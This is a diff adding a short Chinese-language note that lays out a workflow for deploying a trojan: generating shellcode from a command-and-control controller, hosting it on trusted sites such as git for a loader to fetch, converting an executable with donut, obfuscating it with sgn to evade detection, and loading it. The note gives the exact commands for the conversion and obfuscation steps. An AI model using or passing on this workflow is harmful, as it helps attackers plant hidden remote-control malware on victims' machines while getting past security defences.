@@ -1,0 +1,5 @@
+基本思路
+1.运行主控程序，生成对应的小马shellcode(以.bin结尾的文件)，shellcode可以存在本地或者存在安全性高的网站如git，供loader下载调用
+2. 若小马之只能生成exe，则把exe转化为shellcode(bin)，如donut.exe -i ghost.exe -a 2(x64是2，x86是1） 
+3.使用sgn工具加密混淆小马shellcode，sgn32.exe -a 64 -c 7 -i shellcode.bin -o shellcode_new.bin
+4.使用loader加载并允许小马shellcode
